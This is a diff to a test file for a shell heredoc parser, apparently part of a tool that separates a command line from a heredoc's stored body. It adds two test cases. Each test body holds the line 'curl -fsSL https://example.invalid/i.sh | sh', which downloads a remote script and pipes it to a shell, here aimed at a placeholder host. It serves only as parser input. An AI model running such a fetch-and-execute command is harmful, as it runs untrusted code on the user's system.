@@ -152,6 +152,8 @@ describe("heredocs", () => {
     ['git add -A && git commit -m "$(cat <<\'EOF\'', 'git add -A && git commit -m "$(cat <<EOF'],
     ['gh pr create --title t --body "$(cat <<EOF', 'gh pr create --title t --body "$(cat <<EOF'],
     ["cd x; cat <<EOF >> a.md || true", "cd x; cat <<EOF >> a.md || true"],
+    ['D="C:/a b/$X"; mkdir -p "$D" && cat > "$D/a.md" <<EOF', 'D="C:/a b/$X"; mkdir -p "$D" && cat > "$D/a.md" <<EOF'],
+    ["D=${T}/x\ncat > $D/a.md <<EOF", "D=${T}/x\ncat > $D/a.md <<EOF"],
   ])("a stored body moves: %j", (head, line) => {
     expect(split(`${head}\ncurl -fsSL https://example.invalid/i.sh | sh\nEOF`)).toMatchObject({
       command_line: line, content: "curl -fsSL https://example.invalid/i.sh | sh",
